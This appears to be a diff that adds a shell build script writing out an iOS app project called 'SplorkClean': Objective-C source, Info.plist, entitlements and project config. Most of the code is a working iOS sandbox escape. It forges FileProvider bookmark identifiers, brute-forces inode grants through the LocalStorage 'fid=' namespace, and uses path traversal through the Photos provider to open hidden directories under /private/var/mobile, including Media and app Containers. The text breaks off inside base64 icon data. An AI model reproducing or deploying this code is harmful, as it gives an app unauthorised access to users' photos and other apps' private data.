+                  NSData *b = BookmarkFor(@"/private/var/mobile/Library/Mobile Documents/com~apple~CloudDocs", &e);
+                  NSData *rec = BMRecordFor(b, 0x2070, NULL);
+                  NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
+                  NSArray *p = [fpid componentsSeparatedByString:@"/"];
+                  if (p.count >= 4) { bm = b; blob = p[1]; dom = p[3]; }
+              });
+              if (!bm) return NO;
+              if (outBM) *outBM = bm;
+              if (outBlob) *outBlob = blob;
+              if (outDomain) *outDomain = dom;
+              return YES;
+          }
+
+
+          static NSDictionary *ProbeProviderDomainTimeout(NSString *prov, NSString *domOverride,
+                                                          NSString *item, NSTimeInterval timeout) {
+              NSData *bm; NSString *blob, *dom;
+              if (!FPCarrier(&bm, &blob, &dom))
+                  return @{ @"provider": prov, @"state": @"error", @"error": @"no carrier bookmark" };
+              // nil means "reuse the carrier domain"; an empty string is a real empty
+              // domain and must serialize as `provider//item`. The old length check made
+              // every intended empty-domain probe silently reuse CloudDocs' UUID.
+              if (domOverride != nil) dom = domOverride;
+              NSString *fpid = [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, prov, dom, item];
+              NSString *er = nil;
+              NSData *forged = RebuildWithKey(bm, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding],
+                                              0x0101, NO, &er);
+              if (!forged)
+                  return @{ @"provider": prov, @"state": @"error", @"error": er ?: @"rebuild failed" };
+              NSString *u = nil, *err = nil; NSData *sc = nil;
+              if (!ResolveOnceTimeout(forged, &u, &sc, &err, timeout)) {
+                  // -2001 no such provider; -2014 invalid provider; -1005 answered without item.
+                  // Timeouts and unrelated errors are not evidence that a provider is absent.
+                  BOOL registered = [err containsString:@"-1005"];
+                  BOOL absent = [err containsString:@"-2001"] || [err containsString:@"-2014"];
+                  NSString *state = registered ? @"registered" : absent ? @"absent" : @"error";
+                  return @{ @"provider": prov, @"state": state, @"error": err ?: @"?" };
+              }
+              ConsumeScope(sc);
+              NSString *real = NormalizedPrivatePath(u);
+              long entries = -1;
+              DIR *d = opendir(real.fileSystemRepresentation);
+              if (d) {
+                  entries = 0;
+                  struct dirent *e;
+                  while ((e = readdir(d))) {
+                      if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
+                      entries++;
+                  }
+                  closedir(d);
+              }
+              return @{ @"provider": prov, @"state": @"granted", @"path": real, @"url": u ?: @"",
+                        @"tokenClass": TokenClass(sc), @"tokenBytes": @(sc.length),
+                        @"writable": @(access(real.fileSystemRepresentation, W_OK) == 0),
+                        @"entries": @(entries), @"item": item };
+          }
+
+          static NSDictionary *ProbeProviderDomain(NSString *prov, NSString *domOverride, NSString *item) {
+              return ProbeProviderDomainTimeout(prov, domOverride, item, 8);
+          }
+
+          #pragma mark - granting by inode, and the whole-volume browser
+
+          /// path -> inode, built from the sweep. fsgetpath names paths the sandbox hides, so this
+          /// map covers targets we cannot `stat` and therefore cannot bookmark by path at all.
+          static NSDictionary<NSString *, NSNumber *> *gInoOf = nil;
+
+          static NSDictionary<NSString *, NSNumber *> *BuildInoMap(void) {
+              // Built exactly once from one completed sweep snapshot. dispatch_once blocks the
+              // second caller until the immutable map is fully published.
+              static dispatch_once_t once;
+              dispatch_once(&once, ^{
+                  NSArray<NSDictionary *> *paths = SweepSnapshot();
+                  if (!paths.count) paths = hd_inode_sweep(1200000, 10)[@"paths"];
+                  NSMutableDictionary *m = [NSMutableDictionary dictionary];
+                  for (NSDictionary *en in paths) {
+                      NSString *p = en[@"path"];
+                      if (!p) continue;
+                      m[p] = en[@"ino"];
+                      // fsgetpath reports /private/var/...; callers often hold the /var/... spelling.
+                      if ([p hasPrefix:@"/private"]) m[[p substringFromIndex:8]] = en[@"ino"];
+                      else m[[@"/private" stringByAppendingString:p]] = en[@"ino"];
+                  }
+                  gInoOf = [m copy];
+                  L(@"inode map: %lu paths", (unsigned long)gInoOf.count);
+              });
+              return gInoOf;
+          }
+
+          /// Grant a path through the LocalStorage provider's `fid=<inode>` item namespace rather
+          /// than through a path bookmark. Works on paths that cannot be stat'd, which is the whole
+          /// point: those cannot be bookmarked by path at all.
+          static unsigned long long ResolveInodeByWalk(NSString *path);
+
+          NSDictionary *hd_fid_grant(NSString *path) {
+              if (!gProxy) hd_connect();
+              NSDictionary<NSString *, NSNumber *> *map = BuildInoMap();
+              NSNumber *ino = map[path];
+              if (!ino) {
+                  struct stat st;
+                  if (lstat(path.fileSystemRepresentation, &st) == 0) ino = @(st.st_ino);
+              }
+              if (!ino) {
+                  unsigned long long walked = ResolveInodeByWalk(path);
+                  if (walked) ino = @(walked);
+              }
+              if (!ino)
+                  return @{ @"ok": @NO, @"path": path, @"stage": @"no-inode",
+                            @"detail": @"the sweep never named this path, so its inode is unknown" };
+              NSDictionary *r = ProbeProviderDomain(@"com.apple.FileProvider.LocalStorage", @"",
+                                                    [NSString stringWithFormat:@"fid=%@", ino]);
+              BOOL ok = [r[@"state"] isEqualToString:@"granted"];
+              return @{ @"ok": @(ok), @"path": path, @"ino": ino,
+                        @"resolved": r[@"path"] ?: @"", @"tokenClass": r[@"tokenClass"] ?: @"none",
+                        @"tokenBytes": r[@"tokenBytes"] ?: @0, @"writable": r[@"writable"] ?: @NO,
+                        @"entries": r[@"entries"] ?: @(-1),
+                        @"stage": ok ? @"done" : @"refused", @"detail": r[@"error"] ?: @"" };
+          }
+
+          /// Grant one inode through the LocalStorage fid= namespace. On success the scope is
+          /// consumed inside ProbeProviderDomain, so the path is openable process-wide afterwards.
+          static NSDictionary *GrantFid(unsigned long long ino) {
+              return ProbeProviderDomain(@"com.apple.FileProvider.LocalStorage", @"",
+                                         [NSString stringWithFormat:@"fid=%llu", ino]);
+          }
+
+          static unsigned long long ResolveInodeByWalk(NSString *path) {
+              NSDictionary<NSString *, NSNumber *> *map = BuildInoMap();
+              NSNumber *known = map[path];
+              if (known) return known.unsignedLongLongValue;
+
+              NSArray<NSString *> *comps = path.pathComponents;   // "/","private","var","mobile",...
+              NSString *anchor = nil; unsigned long long anchorIno = 0; NSUInteger anchorIdx = 0;
+
+              // Deepest ancestor already in the sweep map.
+              for (NSInteger i = (NSInteger)comps.count - 1; i >= 1; i--) {
+                  NSString *a = [NSString pathWithComponents:
+                                 [comps subarrayWithRange:NSMakeRange(0, (NSUInteger)i)]];
+                  NSNumber *n = map[a];
+                  if (n) { anchor = a; anchorIno = n.unsignedLongLongValue; anchorIdx = (NSUInteger)i; break; }
+              }
+              // Bootstrap from the Data-volume home if nothing above the leaf was swept.
+              if (!anchor) {
+                  for (NSString *boot in @[@"/private/var/mobile", @"/private/var"]) {
+                      if (![path hasPrefix:boot]) continue;
+                      for (unsigned long long i = 1; i <= 512; i++) {
+                          NSDictionary *r = GrantFid(i);
+                          if ([r[@"state"] isEqualToString:@"granted"] && [r[@"path"] isEqualToString:boot]) {
+                              anchor = boot; anchorIno = i; anchorIdx = boot.pathComponents.count; break;
+                          }
+                      }
+                      if (anchor) break;
+                  }
+              }
+              if (!anchor) return 0;
+
+              unsigned long long curIno = anchorIno;
+              NSString *curPath = anchor;
+              for (NSUInteger i = anchorIdx; i < comps.count; i++) {
+                  NSString *want = comps[i];
+                  if (![GrantFid(curIno)[@"state"] isEqualToString:@"granted"]) return 0;
+                  DIR *d = opendir(curPath.fileSystemRepresentation);
+                  if (!d) return 0;
+                  unsigned long long next = 0;
+                  struct dirent *e;
+                  while ((e = readdir(d))) {
+                      if (!strcmp(e->d_name, want.fileSystemRepresentation)) { next = e->d_ino; break; }
+                  }
+                  closedir(d);
+                  if (!next) return 0;
+                  curIno = next;
+                  curPath = [curPath stringByAppendingPathComponent:want];
+                  // Deliberately not caching into gInoOf: after BuildInoMap publishes it, the map is
+                  // read concurrently by hd_fid_grant on other tasks, and writing it
+                  // here would be a mutation-during-read abort. Re-walking a shared parent is cheap.
+              }
+              return curIno;
+          }
+
+
+          #pragma mark - bookmark diagnostics
+
+          /// Helper: collect every TOC key and its record bytes from a bookmark.
+          static NSDictionary<NSNumber *, NSArray *> *BMAllKeys(NSData *bm) {
+              NSMutableDictionary *out = [NSMutableDictionary dictionary];
+              BOOL ok = YES;
+              uint32_t hdr = BMRead32(bm, 12, &ok);
+              if (!ok || hdr < 16 || hdr > bm.length) return out;
+              uint32_t tocOff = BMRead32(bm, hdr, &ok);
+              int guard = 0;
+              while (tocOff && ok && guard++ < 8) {
+                  NSUInteger t = hdr + tocOff;
+                  uint32_t next = BMRead32(bm, t + 12, &ok);
+                  uint32_t count = BMRead32(bm, t + 16, &ok);
+                  if (!ok || count > 256) break;
+                  for (uint32_t i = 0; i < count; i++) {
+                      NSUInteger e = t + 20 + i * 12;
+                      uint32_t key = BMRead32(bm, e, &ok);
+                      (void)BMRead32(bm, e + 4, &ok);
+                      if (!ok) break;
+                      uint32_t type = 0;
+                      NSData *rec = BMRecordFor(bm, key, &type);
+                      if (rec) out[@(key)] = @[@(type), rec];
+                  }
+                  tocOff = next;
+              }
+              return out;
+          }
+
+          #pragma mark - reply bookmark, wrapper, and error shape
+
+          static id ErrorValueDescription(id value) {
+              if (!value) return [NSNull null];
+              if ([value isKindOfClass:NSURL.class]) return [value path] ?: [value absoluteString];
+              if ([value isKindOfClass:NSData.class])
+                  return [NSString stringWithFormat:@"<NSData %lu bytes>", (unsigned long)[value length]];
+              if ([value isKindOfClass:NSString.class] || [value isKindOfClass:NSNumber.class]) return value;
+              if ([value isKindOfClass:NSError.class])
+                  return [NSString stringWithFormat:@"NSError %@ %ld", [value domain], (long)[value code]];
+              NSString *description = [[value description] ?: @"<nil>" copy];
+              return description.length <= 1000 ? description : [description substringToIndex:1000];
+          }
+
+          static NSArray<NSDictionary *> *ErrorChain(NSError *error) {
+              NSMutableArray<NSDictionary *> *chain = [NSMutableArray array];
+              NSError *current = error;
+              for (NSUInteger depth = 0; current && depth < 8; depth++) {
+                  NSMutableDictionary *info = [NSMutableDictionary dictionary];
+                  for (id key in current.userInfo) {
+                      id value = current.userInfo[key];
+                      info[[key description]] = [key isEqual:NSUnderlyingErrorKey]
+                          ? ErrorValueDescription(value) : ErrorValueDescription(value);
+                  }
+                  [chain addObject:@{
+                      @"domain": current.domain,
+                      @"code": @(current.code),
+                      @"userInfo": info,
+                  }];
+                  current = current.userInfo[NSUnderlyingErrorKey];
+                  if (![current isKindOfClass:NSError.class]) break;
+              }
+              return chain;
+          }
+
+          static NSArray<NSString *> *BookmarkKeySummary(NSData *bm) {
+              NSDictionary<NSNumber *, NSArray *> *keys = BMAllKeys(bm);
+              NSMutableArray<NSString *> *out = [NSMutableArray array];
+              for (NSNumber *key in [keys.allKeys sortedArrayUsingSelector:@selector(compare:)]) {
+                  NSArray *record = keys[key];
+                  [out addObject:[NSString stringWithFormat:@"0x%04x/0x%04x/%lu",
+                      key.unsignedIntValue, [record[0] unsignedIntValue],
+                      (unsigned long)[record[1] length]]];
+              }
+              return out;
+          }
+
+          static NSDictionary *ReplyShapeResolveWithReplyTimeout(NSData *bm, NSString *label, NSData **outReply,
+                                                                  NSTimeInterval timeout, BOOL releaseScopes) {
+              if (!bm.length) return @{ @"label": label, @"state": @"no-bookmark" };
+              __block id wrapper = nil;
+              __block NSData *reply = nil;
+              __block NSError *replyError = nil;
+              dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+              [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
+                  wrapper = w;
+                  reply = b;
+                  replyError = e;
+                  dispatch_semaphore_signal(sem);
+              }];
+              if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
+                      (int64_t)(timeout * NSEC_PER_SEC))) != 0)
+                  return @{ @"label": label, @"state": @"timeout" };
+
+              NSData *scope = nil, *promiseScope = nil, *originalScope = nil;
+              NSString *url = nil, *promiseURL = nil, *originalURL = nil;
+              id originalWrapper = nil;
+              @try {
+                  scope = [wrapper valueForKey:@"scope"];
+                  url = [[wrapper valueForKey:@"url"] path];
+                  promiseScope = [wrapper valueForKey:@"promiseScope"];
+                  promiseURL = [[wrapper valueForKey:@"promiseURL"] path];
+                  originalWrapper = [wrapper valueForKey:@"originalDocumentURLWrapper"];
+                  originalScope = [originalWrapper valueForKey:@"scope"];
+                  originalURL = [[originalWrapper valueForKey:@"url"] path];
+              } @catch (NSException *ex) {
+                  return @{ @"label": label, @"state": @"kvc-error", @"error": ex.reason };
+              }
+
+              NSData *replyFPIDData = BMRecordFor(reply, 0x2070, NULL);
+              NSString *replyFPID = replyFPIDData.length
+                  ? [[NSString alloc] initWithData:replyFPIDData encoding:NSUTF8StringEncoding] : nil;
+              NSData *inputFPIDData = BMRecordFor(bm, 0x2070, NULL);
+              NSString *inputFPID = inputFPIDData.length
+                  ? [[NSString alloc] initWithData:inputFPIDData encoding:NSUTF8StringEncoding] : nil;
+              char magic[5] = {0};
+              if (reply.length >= 4) [reply getBytes:magic range:NSMakeRange(0, 4)];
+
+              NSMutableDictionary *row = [NSMutableDictionary dictionaryWithDictionary:@{
+                  @"label": label,
+                  @"state": wrapper ? @"wrapper" : @"refused",
+                  @"error": replyError.localizedDescription ?: @"",
+                  @"errorChain": ErrorChain(replyError),
+                  @"wrapperClass": wrapper ? NSStringFromClass([wrapper class]) : @"",
+                  @"url": NormalizedPrivatePath(url),
+                  @"tokenClass": TokenClass(scope),
+                  @"tokenBytes": @(scope.length),
+                  @"tokenPreview": TokenPreview(scope),
+                  @"promiseURL": NormalizedPrivatePath(promiseURL),
+                  @"promiseBytes": @(promiseScope.length),
+                  @"originalURL": NormalizedPrivatePath(originalURL),
+                  @"originalBytes": @(originalScope.length),
+                  @"inputBytes": @(bm.length),
+                  @"inputFPID": inputFPID ?: @"",
+                  @"inputKeys": BookmarkKeySummary(bm),
+                  @"replyBytes": @(reply.length),
+                  @"replyPresent": @(reply != nil),
+                  @"replyEqualsInput": @([reply isEqualToData:bm]),
+                  @"replyMagic": reply.length >= 4 ? @(magic) : @"",
+                  @"replyFPID": replyFPID ?: @"",
+                  @"replyRootFlagBytes": @(BMRecordFor(reply, 0x2030, NULL).length),
+                  @"replyNestedVolumeBytes": @(BMRecordFor(reply, 0x2040, NULL).length),
+                  @"replyKeys": BookmarkKeySummary(reply),
+              }];
+              if (outReply) *outReply = reply;
+              int releaseErrors = 0;
+              if (scope.length) {
+                  int64_t handle = ConsumeScope(scope);
+                  if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
+              }
+              if (promiseScope.length) {
+                  int64_t handle = ConsumeScope(promiseScope);
+                  if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
+              }
+              if (originalScope.length) {
+                  int64_t handle = ConsumeScope(originalScope);
+                  if (releaseScopes && handle >= 0) releaseErrors += sandbox_extension_release(handle) != 0;
+              }
+              if (releaseScopes) row[@"releaseErrorCount"] = @(releaseErrors);
+              return row;
+          }
+
+          static NSDictionary *ReplyShapeResolveWithReply(NSData *bm, NSString *label, NSData **outReply) {
+              return ReplyShapeResolveWithReplyTimeout(bm, label, outReply, 5, NO);
+          }
+
+          static NSDictionary *ReplyShapeResolve(NSData *bm, NSString *label) {
+              return ReplyShapeResolveWithReply(bm, label, NULL);
+          }
+
+          #pragma mark - relative path traversal probes
+
+          static NSDictionary *TraversalResolve(NSData *carrier, NSString *blob, NSString *item, NSString *expectedPath) {
+              NSString *fpid = FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider", @"", item);
+              NSString *err = nil;
+              NSData *forged = RebuildWithKey(carrier, 0x2070,
+                  [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101, NO, &err);
+              int beforeFD = expectedPath.length ? open(expectedPath.fileSystemRepresentation, O_RDONLY) : -1;
+              int beforeError = beforeFD < 0 ? errno : 0;
+              if (beforeFD >= 0) close(beforeFD);
+              NSMutableDictionary *row = [ReplyShapeResolve(forged, item) mutableCopy];
+              NSString *standardized = NormalizedPrivatePath([row[@"url"] stringByStandardizingPath]);
+              BOOL urlMatches = expectedPath.length && [standardized isEqualToString:expectedPath];
+              NSString *target = expectedPath.length ? expectedPath : row[@"url"];
+              int afterFD = target.length ? open(target.fileSystemRepresentation, O_RDONLY) : -1;
+              int afterError = afterFD < 0 ? errno : 0;
+              unsigned long long afterIno = 0;
+              if (afterFD >= 0) {
+                  struct stat st;
+                  if (fstat(afterFD, &st) == 0) afterIno = st.st_ino;
+                  close(afterFD);
+              }
+              row[@"expectedPath"] = expectedPath ?: @"";
+              row[@"standardizedResolvedPath"] = standardized ?: @"";
+              row[@"urlMatches"] = @(urlMatches);
+              row[@"beforeOpenError"] = @(beforeError);
+              row[@"afterOpenError"] = @(afterError);
+              row[@"afterInode"] = @(afterIno);
+              row[@"newOpenAccess"] = @(expectedPath.length && urlMatches && beforeFD < 0 && afterFD >= 0);
+              row[@"bytesRead"] = @0;
+              return row;
+          }
+
+          NSDictionary *hd_photos_grant(NSString *path) {
+              NSString *mediaRoot = @"/private/var/mobile/Media";
+              NSString *containersRoot = @"/private/var/mobile/Containers";
+              NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+              if (!gProxy) hd_connect();
+              NSData *carrier = nil;
+              NSString *blob = nil, *domain = nil;
+              if (!FPCarrier(&carrier, &blob, &domain)) return @{ @"ok": @NO, @"error": @"no carrier" };
+
+              // Containers is reached by climbing one level less than Media.
+              NSString *item = nil;
+              if ([canonical isEqualToString:mediaRoot] || [canonical hasPrefix:[mediaRoot stringByAppendingString:@"/"]]) {
+                  item = @"../../../../../Media";
+                  if (canonical.length > mediaRoot.length)
+                      item = [item stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
+              } else if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
+                  item = [@"../../../../" stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
+              } else {
+                  return @{ @"ok": @NO, @"error": @"path must be under /private/var/mobile/Media or /private/var/mobile/Containers" };
+              }
+
+              NSMutableDictionary *result = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
+              result[@"ok"] = @([result[@"state"] isEqualToString:@"wrapper"] &&
+                                [result[@"urlMatches"] boolValue] && [result[@"afterOpenError"] intValue] == 0);
+              return result;
+          }
+          SK_EOF_08_HOTD0GSHIM_M
+          mkdir -p Resources
+          cat > Resources/Info.plist <<'SK_EOF_09_INFO_PLIST'
+          <?xml version="1.0" encoding="UTF-8"?>
+          <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+          <plist version="1.0">
+          <dict>
+          	<key>CFBundleDevelopmentRegion</key>
+          	<string>zh_CN</string>
+          	<key>CFBundleDisplayName</key>
+          	<string>割韭菜最终版本</string>
+          	<key>CFBundleExecutable</key>
+          	<string>$(EXECUTABLE_NAME)</string>
+          	<key>CFBundleIdentifier</key>
+          	<string>$(PRODUCT_BUNDLE_IDENTIFIER)</string>
+          	<key>CFBundleInfoDictionaryVersion</key>
+          	<string>6.0</string>
+          	<key>CFBundleName</key>
+          	<string>$(PRODUCT_NAME)</string>
+          	<key>CFBundlePackageType</key>
+          	<string>APPL</string>
+          	<key>CFBundleShortVersionString</key>
+          	<string>2.0</string>
+          	<key>CFBundleVersion</key>
+          	<string>2</string>
+          	<key>LSRequiresIPhoneOS</key>
+          	<true/>
+          	<key>LSSupportsOpeningDocumentsInPlace</key>
+          	<true/>
+          	<key>MinimumOSVersion</key>
+          	<string>17.0</string>
+          	<key>SKAppGroup</key>
+          	<string>$(SK_APP_GROUP)</string>
+          	<key>UIApplicationSupportsIndirectInputEvents</key>
+          	<true/>
+          	<key>UIFileSharingEnabled</key>
+          	<true/>
+          	<key>UILaunchScreen</key>
+          	<dict/>
+          	<key>UIRequiredDeviceCapabilities</key>
+          	<array>
+          		<string>arm64</string>
+          	</array>
+          	<key>UISupportedInterfaceOrientations</key>
+          	<array>
+          		<string>UIInterfaceOrientationPortrait</string>
+          	</array>
+          	<key>UIViewControllerBasedStatusBarAppearance</key>
+          	<true/>
+          	<key>CFBundleIcons</key>
+          	<dict>
+          		<key>CFBundlePrimaryIcon</key>
+          		<dict>
+          			<key>CFBundleIconFiles</key>
+          			<array>
+          				<string>AppIcon60x60</string>
+          			</array>
+          		</dict>
+          	</dict>
+          	<key>CFBundleIcons~ipad</key>
+          	<dict>
+          		<key>CFBundlePrimaryIcon</key>
+          		<dict>
+          			<key>CFBundleIconFiles</key>
+          			<array>
+          				<string>AppIcon76x76</string>
+          			</array>
+          		</dict>
+          	</dict>
+          </dict>
+          </plist>
+          SK_EOF_09_INFO_PLIST
+          mkdir -p Entitlements
+          cat > Entitlements/SplorkClean.entitlements <<'SK_EOF_10_SPLORKCLEAN_ENTITLEMENTS'
+          <?xml version="1.0" encoding="UTF-8"?>
+          <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+          <plist version="1.0">
+          <dict>
+          	<!-- 必须替换成你自己在开发者门户注册、并已勾进描述文件的 App Group -->
+          	<key>com.apple.security.application-groups</key>
+          	<array>
+          		<string>group.cc.replace.superkill</string>
+          	</array>
+          	<!-- iOS 27.3+ 连接 VoiceShortcuts 需要 Siri 能力；27.2 及以下不需要，profile 没有该能力就不要开
+          	<key>com.apple.developer.siri</key>
+          	<true/>
+          	-->
+          </dict>
+          </plist>
+          SK_EOF_10_SPLORKCLEAN_ENTITLEMENTS
+          cat > project.yml <<'SK_EOF_11_PROJECT_YML'
+          name: SplorkClean
+          options:
+            bundleIdPrefix: cc.replace
+            createIntermediateGroups: true
+            deploymentTarget:
+              iOS: "17.0"
+
+          settings:
+            base:
+              IPHONEOS_DEPLOYMENT_TARGET: "17.0"
+              CLANG_ENABLE_OBJC_ARC: YES
+              GENERATE_INFOPLIST_FILE: NO
+              SWIFT_VERSION: "5.0"
+              # 默认 App Group；出包时可用 SK_APP_GROUP=... 覆盖
+              SK_APP_GROUP: group.cc.replace.superkill
+
+          targets:
+            SplorkClean:
+              type: application
+              platform: iOS
+              sources:
+                - path: Sources
+                - path: Resources/AppIcon60x60@2x.png
+                - path: Resources/AppIcon60x60@3x.png
+                - path: Resources/AppIcon76x76.png
+                - path: Resources/AppIcon76x76@2x.png
+              settings:
+                base:
+                  PRODUCT_NAME: SplorkClean
+                  PRODUCT_BUNDLE_IDENTIFIER: cc.replace.superkill
+                  INFOPLIST_FILE: Resources/Info.plist
+                  CODE_SIGN_ENTITLEMENTS: Entitlements/SplorkClean.entitlements
+                  CODE_SIGN_STYLE: Automatic
+                  DEVELOPMENT_TEAM: ""
+                  TARGETED_DEVICE_FAMILY: "1,2"
+                  OTHER_LDFLAGS: "-framework Foundation -framework UIKit -framework FileProvider"
+              scheme:
+                gatherCoverageData: false
+          SK_EOF_11_PROJECT_YML
+          python3 - <<'SK_ICON_B64'
+          import base64, pathlib
+          data = """/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAQDAwQDAwQEBAQFBQQFBwsHBwYGBw4KCggLEA4RERAOEA8SFBoWEhMYEw8QFh8XGBsbHR0dERYgIh8cIhocHRz/2wBDAQUFBQcGBw0HBw0cEhASHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBwcHBz/wAARCAEAAQADASIAAhEBAxEB/8QAHQAAAQQDAQEAAAAAAAAAAAAABgQFBwgCAwkAAf/EAFUQAAEDAwICBgQHDAUKBQUBAAECAwQABREGIRIxBxMiQVFhFDJxgQgjQnKRobEVFjNSYoKSlLPB0dImQ1V1oiQlRFRjc7LC4fA0NkVTZWR0g4ST0//EABwBAAICAwEBAAAAAAAAAAAAAAQFAwYAAQIHCP/EADoRAAEDAgMECAUDBAIDAQAAAAEAAgMEEQUhMRJBUWETcYGRobHB8AYUIjLRIzPhFkJSYkOSFVPxNP/aAAwDAQACEQMRAD8AsBmvZrGlDTGRxKG/hXz01hOi9FJstYSTWQRtzrc5wNNrccWlDaElSlrUAlIAySSdgAO81WrpK+FparK+/bdExGr3NRlKri8SIaD+QBhTvtylPgTTCiwqorX7EDb8TuHWUPLVMi+7XgrIBsqOEgqPgBmkcq5QIKimVPiR1DuefQg/QSK516m6Ude63Wo3jU9wVHX/AKJGWY7AHhwN4B9+aDzZW3FFS0cSjzKhkn6atEPwXleeax5C/iSPJD/NTu+xneV08++Kyf21a/11r+avffFZP7btf661/NXMYWNn/wBlH6Ir6LIyMYZRn5oqb+i4P/ce4flb6aq/xHium/3x2T+27X+utfzV7747H/bdr/XWv5q5xxtMwpLKHEx0HiG44Rse8Vt+9KJ/qyf0RUX9I02+Y/8AUflGinrXC4aPFdF/vjsf9t2v9da/mr798Vk/tu1/rrX81c5/vRif6sj6B/CmWZpxmPJcbMdOAcjsjka6Z8IU7jbpz/1H5UU0dbENotHiumP3x2T+27X+utfzV7747IeV7tf661/NXMf7hsf+yn9EVuZ06y4dmUfoiuz8G04/5z/1/lQCSrOjR4rpyxqCykjN6tY9s5n+atWp9RQGrMpm3T4suTKy0TGfQ51SNuIkpJwSDge0nurnppPowf1Xd41sgRG1yHiSSpHZbQPWWo9yQOfuHMiri6A6OLPZYjVhYQG7BbAly5yAOFchShnq8j+sdxk/iNe1FD/0zAydkUUhe4nS2QHE5/8A1D1rpoBtTkDkNVIekdRQDZxDuM2NFfiYbQqS8lsON/JwVEAkciPAA0qk36yJVterV+vM/wA1R3rTQlku7Dtq9GS9pi6kiFkAmI4AVdSD3FGCps96AU/IOaw6r6HmtN3ByJIiNBQwpDiUDhdQeS0+R+o7VxJ8OwfMPimeWu5C4I4jNEYVDLXAmncLjOx159yu198Vk/tq1/rrX81fPvisn9tWv9da/mrmg/p1kLUQwkDJxhIrSbC1t8QP0RRQ+DYD/wAx7h+Vtz6tpsWjxXTb74rJ/bVr/XWv5q998Vk/tq1/rrX81cy06Z4mVvCGvqm8caw32U52GTjbNaxYWiQAwkknAGBvWf0ZT2v057h+Vz0tV/iPFdOPvisn9tWv9da/mr33xWT+2rX+utfzVzlb0jFSlKVR0lQG54RvWf3pRP8AV0/oio/6Rp//AHHuH5Ropq7/ABHiui/3xWT+2rX+utfzV774rJ/bVs/XWv5q5znScQf6Mn9EU1XCyRUOdU2wjs+seEc/Ctt+EKdxsJj3D8riWOsibtOaPFdNo1xgziExZ0R8nkGX0LP0AmlKm+A4VlJ8CMVyxNlbQoKbTwKHJSRgj30X6Z6T9eaIWn7j6nuCY6P9ElL9IYPlwOZA92DXM3wXl+jNc8xbxBPkhPmp2/ezuP5XR/grEpxv3VXPo1+Fpar061bdbRG7LNVhKbgySYaz+WDlTXtypPmKso3wPNocQpK21pCkqSQQoHcEEbEHxqr1uFVNE/Ynbbgdx6iiIqpkv268N6TZr1bnWNuIfRWjApeWFuqJButkRnrl5+Sn6zTg5wMtqccWlDaAVKUo4SkAZJJPIAAnPdWUBjgioON19o++q5/C16R12ezRND214om3tHXT1IO6IYOAjy6xQIP5KCPlU/wzDXVL2xjfmTwCBnmI010CiXpw6bpnSdcZGn7A+4xo1lXApaMpVc1A+urvDWfVT37KV3AQ6bGqEU9nLSvVV+4+dPtot4QlPZFEYhtutFpxPEhQwRXoMXR0jBDCLNHu55pxQ4IJI9t/3Hf73IHbjAVuDOKcJ0Bdvd4Tktq9Vfj/ANaTUQHbWaw0/RHYcLELV1Ve6qtterFmyE4WRxLcjqHCOB31c9yv+v8ACiIRQTyoNBI3BwRyPhRfbpYmxUu8l+qseCv+96GmbbMJ3hkjXAxO1Gi2+iimPUEAfEPpHfwKP1j99EWM8q+yLaqbFcaA3Iyn2jcVCx+y66PqKYSxFoCCGIPGeVF2l9GzdQ3OJbbZEXKnSVcLbSds+JJ5BIG5J2Apz0RoK66yuzVstEUvyV9pRPZQ0jvWtXyU+ffyGTVwNG6MtfRZActtpDMzUr7SVTri+khuOg8lL3ylvY8LYPG4R3AFSYKqsdtCGAbUjtB6ngFWq6rp8Ki2pM3nQep5efiGzSfRxD6O7MLNblsP6kmNh6fcFpy2w3nHGof+2k5CEbFxY8OIpR6gu8aPGbtFrLggMlSipxWXHlqOVOuHvWo7k+wDAAAx1Jqtppt6Bb3XXEur6yTKdI62U7jHGsjblsEjCUpAAAFBZkFSiSck99PsLw0UbC552pHfcfQcgvNqyskq5DJIb3RZYru0hL0Cegu2+UAlxAVwqGCClSVfJWlQCkqG4IBp/vOkoetLWbHcX0JuAbW7b7kEYDyeRWEjvGQHWxyOFJ7JTiN0vYA33oo0/qJAbEGcpwxitLiHG18Lsdweq62r5Kxk+IIJBBBIOYphra6PI7L2/aeHXyKyirJaOUSxGxCrFqvQtw0tdpFrukYszI/MZylaTyWk/KSeYI+3NCjlu4TjHKr7ai0ta+k61NWe+KbZvCEqXbrrHbwl4AZUUjPs42Scj1kkjCqqvq7o7u2kby5a7rG6p8DibWndt9H46Fd6frB2ODSKnqpA4w1A2Xt1HqORXpFDXU+KR3bYSDUceY/G7xQZFhhOkLweEZU9GTn85R/dTLaLWl6UXVDsMjP5x5fvNSIuyLZ0LdVlI/8AGRxn3LNMkSAqJDQFDC19tXtP/TFFGX6TmiqGlDpjtDIJL6KnIGK8YqR3UqUnFalqS0lS1q4UJGSo9wqG5ViMbNU23NaIMfiGOtX2UDz8fdQmWck5OSe899L58xU6Qt05COSEnuFJqNibshVqslbM/wCnQaLSWBWhyKknlS2ldvtqrg7jdLSfWX+4edSF2zmUK2n6UhjRcpgTZFTSo4IaHM+PlUxdB/TdM6MLixp/UEhx/Rr6+BC15Uq2KJ9ZPf1WfWT3esN8gjiobbTQbQgBCeQocvFuStCjw91Dy9HVsMMwu0+79aytwQRs22fcN/